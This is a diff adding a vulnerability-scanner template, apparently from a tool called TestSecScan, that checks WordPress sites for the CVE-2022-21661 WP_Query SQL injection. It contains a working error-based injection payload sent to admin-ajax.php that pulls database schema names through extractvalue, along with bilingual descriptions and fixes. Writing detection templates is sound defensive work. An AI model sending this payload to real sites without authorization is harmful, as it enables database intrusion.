@@ -1,0 +1,71 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2429
+CVEId: CVE-2022-21661
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /wp-admin/admin-ajax.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: action=test&data={"tax_query":[{"field":"term_taxonomy_id","terms":["1) and extractvalue(rand(),concat(0x5e,(select group_concat(schema_name) from information_schema.SCHEMATA)))#"]}]}
+    AdditionalParams: ""
+    Remark: 探测请求：注入 updatexml/extractvalue 报错向量
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: XPATH syntax error
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - wordpress
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WordPress WP_Query SQL 注入漏洞 CVE-2022-21661
+    Description: |-
+      WordPress是一个用PHP编写的免费开源内容管理系统，由于clean_query函数的校验不当，导致了可能通过插件或主题以某种方式从而触发SQL注入的情况。这已经在WordPress5.8.3中进行了修复。影响版本可以追溯到3.7.37。 参考链接： + https://github.com/WordPress/wordpress-develop/security/advisories/GHSA-6676-cqfm-gw84
+      注入 updatexml/extractvalue 报错向量，MySQL 报错回显 XPATH syntax error 即判定；只触发报错，不读取数据。
+      后端非 MySQL、自定义错误页吞掉报错或接口需鉴权时漏报。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: WordPress WP_Query SQL 注入漏洞 CVE-2022-21661
+  en:
+    Name: WordPress SQL Injection (Error-based)
+    Description: |-
+      Injects an updatexml/extractvalue error vector; a MySQL "XPATH syntax error" echo confirms it. Error probing only.
+      Misses on non-MySQL backends, swallowed errors, or authenticated endpoints.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: WordPress
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2022-21661
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
